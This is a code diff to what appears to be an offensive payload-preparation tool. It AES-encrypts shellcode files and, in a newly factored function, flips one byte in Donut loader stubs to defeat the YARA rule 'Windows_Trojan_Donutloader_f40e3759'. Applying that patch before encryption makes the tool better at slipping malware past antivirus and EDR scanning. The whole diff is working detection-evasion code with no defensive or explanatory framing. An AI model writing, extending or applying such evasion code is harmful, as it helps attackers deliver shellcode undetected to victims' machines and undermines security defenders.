@@ -143,7 +143,7 @@ def encrypt_shellcode_file(input_path: Path, output_path: Path, cfg: dict) -> bo
         return False
     key = cfg["key"].encode().ljust(32, b'\x00')[:32]
     iv  = cfg["iv"].encode().ljust(16,  b'\x00')[:16]
-    raw = input_path.read_bytes()
+    raw = patch_donut_bytes(input_path.read_bytes())
     enc = AES.new(key, AES.MODE_CBC, iv).encrypt(pkcs7_pad(raw, AES.block_size))
     output_path.parent.mkdir(parents=True, exist_ok=True)
     output_path.write_bytes(enc)
@@ -186,20 +186,25 @@ _DONUT_YARA_SIG = bytes([
     0x30, 0x08, 0x00, 0x00,
 ])
 
+def patch_donut_bytes(data: bytes) -> bytes:
+    """Return `data` with the Donut YARA stub signature neutralised (in-memory)."""
+    buf = bytearray(data)
+    sig = _DONUT_YARA_SIG
+    for i in range(len(buf) - len(sig) + 1):
+        if buf[i:i + len(sig)] == sig:
+            buf[i] = 0x07     # length field: 6 → 7 (breaks YARA, harmless at runtime)
+            return bytes(buf)
+    return data               # signature not present — nothing to do
+
 def _patch_donut_stub(path: Path) -> bool:
-    data = bytearray(path.read_bytes())
-    idx  = -1
-    sig  = _DONUT_YARA_SIG
-    for i in range(len(data) - len(sig) + 1):
-        if data[i:i + len(sig)] == sig:
-            idx = i
-            break
-    if idx == -1:
+    original = path.read_bytes()
+    patched  = patch_donut_bytes(original)
+    if patched is original:
         info("Donut YARA signature not found in output — no patch needed")
         return True
-    data[idx] = 0x07          # length field: 6 → 7 (breaks YARA, harmless at runtime)
-    path.write_bytes(bytes(data))
-    ok(f"Donut stub patched at 0x{idx:x}  (Windows_Trojan_Donutloader_f40e3759 neutralised)")
+    path.write_bytes(patched)
+    sig_offset = original.find(_DONUT_YARA_SIG)
+    ok(f"Donut stub patched at 0x{sig_offset:x}  (Windows_Trojan_Donutloader_f40e3759 neutralised)")
     return True
 
 
